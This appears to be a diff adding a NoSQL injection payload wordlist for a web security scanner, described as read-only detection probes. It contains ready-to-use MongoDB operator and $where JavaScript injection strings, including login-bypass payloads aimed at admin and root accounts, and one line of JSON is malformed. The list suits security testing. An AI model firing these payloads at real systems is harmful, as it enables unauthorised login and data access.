@@ -1,0 +1,148 @@
+# NoSQL Injection Detection Probes — WebProof
+# Non-destructive, read-only operators only.
+# Sources: OWASP Testing Guide, PayloadsAllTheThings (MIT), HackTricks
+# LƯU Ý: safety_filter() chặn dấu ; — KHÔNG dùng payload có semicolons
+
+# ===================================================================
+# 1. MONGODB OPERATOR INJECTION — QUERY STRING
+# ===================================================================
+[$ne]=
+[$ne]=unknown
+[$ne]=0
+[$ne]=1
+[$ne]=null
+[$gt]=
+[$gt]=0
+[$gt]=unknown
+[$lt]=
+[$lt]=~
+[$lt]=99999
+[$gte]=
+[$gte]=0
+[$lte]=
+[$lte]=~
+[$regex]=.*
+[$regex]=^a
+[$regex]=^admin
+[$regex]=^root
+[$regex]=^user
+[$regex]=^test
+[$exists]=true
+[$exists]=false
+[$in][]=admin
+[$in][]=test
+[$in][]=root
+[$nin][]=nonexistent
+[$nin][]=impossible
+[$size]=0
+[$size]=1
+[$type]=2
+[$type]=string
+[$not]=invalid
+
+# ===================================================================
+# 2. MONGODB OPERATOR INJECTION — JSON BODY
+# ===================================================================
+{"$gt":""}
+{"$ne":""}
+{"$ne":null}
+{"$ne":0}
+{"$ne":1}
+{"$regex":".*"}
+{"$regex":"^a"}
+{"$regex":"^admin"}
+{"$regex":"^root"}
+{"$gt":"","$lt":"~"}
+{"$gte":"",""$lte":"~"}
+{"$exists":true}
+{"$exists":false}
+{"$in":["admin","test"]}
+{"$in":["admin","root","user"]}
+{"$nin":["unknown"]}
+{"$nin":["impossible","nonexistent"]}
+{"$where":"1==1"}
+{"$where":"this.password.match(/.*/)"}
+{"$where":"return true"}
+{"$where":"this.username=='admin'"}
+
+# ===================================================================
+# 3. AUTHENTICATION BYPASS PAYLOADS
+# ===================================================================
+{"username":{"$ne":""},"password":{"$ne":""}}
+{"username":{"$gt":""},"password":{"$gt":""}}
+{"username":{"$regex":".*"},"password":{"$regex":".*"}}
+{"username":"admin","password":{"$ne":""}}
+{"username":"admin","password":{"$gt":""}}
+{"username":"admin","password":{"$regex":".*"}}
+{"username":{"$in":["admin"]},"password":{"$gt":""}}
+{"username":{"$in":["admin","root"]},"password":{"$ne":""}}
+{"username":{"$ne":"nonexistent"},"password":{"$ne":"nonexistent"}}
+{"username":{"$exists":true},"password":{"$exists":true}}
+{"user":{"$ne":""},"pass":{"$ne":""}}
+{"login":{"$ne":""},"password":{"$ne":""}}
+{"email":{"$regex":".*"},"password":{"$gt":""}}
+
+# ===================================================================
+# 4. JAVASCRIPT INJECTION ($where) — NO SEMICOLONS
+# ===================================================================
+true, $where: '1 == 1'
+0, $where: 'return true'
+1 || 1==1
+' || '1'=='1
+{$where: '1 == 1'}
+{$where: 'return true'}
+{$where: 'this.a != "nonexistent"'}
+this.password.match(/.*/)
+' || '' == '
+" || "" == "
+'||'1
+true || '' == '
+
+# ===================================================================
+# 5. URL-ENCODED OPERATORS
+# ===================================================================
+%5B%24ne%5D=
+%5B%24gt%5D=
+%5B%24lt%5D=
+%5B%24regex%5D=.*
+%5B%24exists%5D=true
+username%5B%24ne%5D=&password%5B%24ne%5D=
+username%5B%24gt%5D=&password%5B%24gt%5D=
+username%5B%24regex%5D=.*&password%5B%24regex%5D=.*
+%7B%22%24gt%22%3A%22%22%7D
+%7B%22%24ne%22%3A%22%22%7D
+%7B%22%24regex%22%3A%22.*%22%7D
+
+# ===================================================================
+# 6. NESTED / DEEP OPERATOR INJECTION
+# ===================================================================
+{"username":{"$ne":""},"password":{"$ne":""},"$or":[{},{"a":"a"}]}
+{"$or":[{"username":"admin"},{"username":"root"}],"password":{"$ne":""}}
+{"$and":[{"username":{"$ne":""}},{"password":{"$ne":""}}]}
+{"username":{"$not":{"$eq":"nonexistent"}},"password":{"$not":{"$eq":"nonexistent"}}}
+{"$nor":[{"username":"impossible"}],"password":{"$gt":""}}
+
+# ===================================================================
+# 7. FIELD VARIATIONS (common field names)
+# ===================================================================
+[user][$ne]=unknown
+[user][$exists]=true
+[user][$regex]=.*
+[username][$ne]=unknown
+[username][$regex]=.*
+[email][$ne]=unknown
+[email][$regex]=.*
+[account][$ne]=unknown
+[id][$ne]=unknown
+[id][$gt]=0
+[uid][$ne]=unknown
+[role][$ne]=unknown
+[role][$regex]=.*
+[login][$ne]=unknown
+[pass][$ne]=unknown
+[password][$ne]=unknown
+[token][$ne]=unknown
+[token][$exists]=true
+[session][$ne]=unknown
+[admin][$ne]=false
+[admin][$eq]=true
